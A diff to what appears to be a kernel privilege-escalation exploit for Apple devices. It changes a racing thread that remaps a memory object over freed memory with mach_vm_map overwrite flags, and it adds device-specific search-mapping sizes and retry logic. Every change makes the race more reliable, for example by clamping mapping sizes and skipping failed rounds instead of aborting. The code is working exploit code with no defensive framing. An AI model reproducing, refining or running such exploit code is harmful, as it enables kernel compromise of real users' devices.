@@ -71,6 +71,7 @@ volatile mach_vm_address_t freeTarget = 0;
 volatile mach_vm_size_t freeTargetSize = 0;
 volatile mem_entry_name_port_t targetObject = 0;
 volatile memory_object_offset_t targetObjectOffset = 0;
+volatile uint64_t gSearchMappingSize = 0;
 
 NSMutableDictionary<NSNumber *, id> *gMlockDict;
 
@@ -155,12 +156,22 @@ void *free_thread(void *arg)
 	while (goSync != 0) {
 		while (raceSync == 0);
 
+		mach_vm_address_t mapTarget = freeTarget;
+		mach_vm_size_t mapSize = freeTargetSize;
+		if (gSearchMappingSize && targetObjectOffset + mapSize > gSearchMappingSize) {
+			if (targetObjectOffset >= gSearchMappingSize) {
+				raceSync = 0;
+				continue;
+			}
+			mapSize = gSearchMappingSize - targetObjectOffset;
+		}
+
 		kern_return_t kr = KERN_FAILURE;
 		int lastErr = 0;
 		for (int mapTry = 0; mapTry < 64; mapTry++) {
 			kr = mach_vm_map(mach_task_self(),
-							 &freeTarget,
-							 freeTargetSize,
+							 &mapTarget,
+							 mapSize,
 							 0,
 							 VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,
 							 targetObject,
@@ -171,14 +182,15 @@ void *free_thread(void *arg)
 							 VM_INHERIT_NONE);
 			if (kr == KERN_SUCCESS) break;
 			lastErr = kr;
+			mapTarget = freeTarget;
 			usleep(100);
 		}
 
 		if (kr != KERN_SUCCESS) {
-			printf("[-] mach_vm_map failed !!! kr=%d (%s) tries=64\n", lastErr, mach_error_string(lastErr));
-			printf("[+] freeTarget: %#llx size=%#llx offset=%#llx\n", freeTarget, freeTargetSize, (uint64_t)targetObjectOffset);
-			printf("[+] targetObject: %#x\n", targetObject);
-			FAILURE(0);
+			printf("[-] mach_vm_map failed, skip round: kr=%d (%s) target=%#llx size=%#llx offset=%#llx\n",
+				   lastErr, mach_error_string(lastErr), (uint64_t)freeTarget, (uint64_t)mapSize, (uint64_t)targetObjectOffset);
+			raceSync = 0;
+			continue;
 		}
 
 		raceSync = 0;
@@ -555,6 +567,7 @@ void pe_v1(void)
 	uint64_t searchMappingSize = isA18Device ? (0x10 * PAGE_SIZE) : (0x2000 * PAGE_SIZE);
 	uint64_t totalSearchMappingSize = totalSearchMappingPagesNum * PAGE_SIZE;
 	uint64_t searchMappingNum = totalSearchMappingSize / searchMappingSize;
+	gSearchMappingSize = searchMappingSize;
 
 	printf("[i] totalSearchMappingPagesNum: %#llx\n", totalSearchMappingPagesNum);
 	printf("[i] searchMappingSize: %#llx\n", searchMappingSize);
